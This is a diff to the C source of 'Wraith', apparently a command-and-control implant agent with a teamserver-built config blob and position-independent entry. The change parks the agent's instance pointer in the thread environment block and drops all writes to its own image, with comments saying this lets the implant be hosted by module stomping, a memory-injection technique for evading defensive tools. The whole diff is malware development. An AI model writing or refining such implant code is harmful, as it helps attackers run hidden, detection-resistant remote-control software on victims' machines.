@@ -1,17 +1,17 @@
 #include <Wraith.h>
 
-/* inside this file the macro is dropped so the assignments and the
- * direct accesses compile against the variable itself */
+/* inside this file the macro is dropped so the park and the reads below
+ * spell out what actually happens */
 #undef Instance
 
-static PINSTANCE InstancePtr = NULL;
-
-PINSTANCE WraithInstanceGet( VOID )
-{
-    return InstancePtr;
-}
-
-#define Instance InstancePtr
+/* the instance parks in the teb. every other slot either belongs to
+ * someone (tls slots go through tlsalloc) or would force a write into
+ * the image which a module stomp can not give us: the pages around the
+ * blob keep hosting live host code and flipping them breaks that code.
+ * ArbitraryUserPointer is documented as free application storage and
+ * is thread private, and the agent only ever runs on its own thread
+ */
+#define Instance ( *( ( PINSTANCE * ) ( ( PBYTE ) NtCurrentTeb() + 0x28 ) ) )
 
 /*!
  *  the baked in config blob. emitted by the teamserver payload builder.
@@ -25,38 +25,19 @@ SEC_DATA BYTE AgentConfig[] = CONFIG_BYTES;
  *  entry, through our own thread started from DllMain or at offset zero
  *  of the flat pic blob.
  *
- *  the instance lives on the heap. the only writes into the image itself
- *  happen while this function runs, so a loader that hands us read +
- *  execute only still works: the writable span the extractor baked into
- *  the entry stub gets flipped to readwrite for the duration of the init
- *  and back to the original protection afterwards. no page that holds
- *  code ever gets a writable protection.
+ *  the instance lives on the heap and parks in the teb of this thread.
+ *  nothing in this function or anywhere else in the agent ever writes
+ *  into the image itself, which is what lets a module stomp host us:
+ *  the pages around the blob keep their original protection the whole
+ *  time
  */
 VOID WraithMain(
     IN PVOID ModuleInst,
-    IN UINT64 DataOffset,
-    IN UINT64 DataLength
+    IN PVOID Reserved
 ) {
-    BOOL ( WINAPI *VirtualProtectFn ) ( PVOID, SIZE_T, DWORD, PDWORD ) = NULL;
     PVOID ( WINAPI *LocalAllocFn ) ( UINT, SIZE_T ) = NULL;
-    PVOID  Kernel32    = NULL;
-    DWORD  OldProtect  = 0;
-    BOOL   Flipped     = FALSE;
 
-    Kernel32 = LdrModulePeb( H_MODULE_KERNEL32 );
-    if ( ! Kernel32 ) {
-        return;
-    }
-
-    if ( DataLength > 0 ) {
-        VirtualProtectFn = LdrFunctionAddr( Kernel32, H_FUNC_VIRTUALPROTECT );
-        if ( VirtualProtectFn != NULL &&
-             VirtualProtectFn( ( PBYTE ) ModuleInst + DataOffset, ( SIZE_T ) DataLength, PAGE_READWRITE, &OldProtect ) ) {
-            Flipped = TRUE;
-        }
-    }
-
-    LocalAllocFn = LdrFunctionAddr( Kernel32, H_FUNC_LOCALALLOC );
+    LocalAllocFn = LdrFunctionAddr( LdrModulePeb( H_MODULE_KERNEL32 ), H_FUNC_LOCALALLOC );
     if ( ! LocalAllocFn ) {
         return;
     }
@@ -69,10 +50,6 @@ VOID WraithMain(
     CommandsInit();
 
     WraithInit( ModuleInst );
-
-    if ( Flipped ) {
-        VirtualProtectFn( ( PBYTE ) ModuleInst + DataOffset, ( SIZE_T ) DataLength, OldProtect, &OldProtect );
-    }
 
     WraithRoutine();
 }
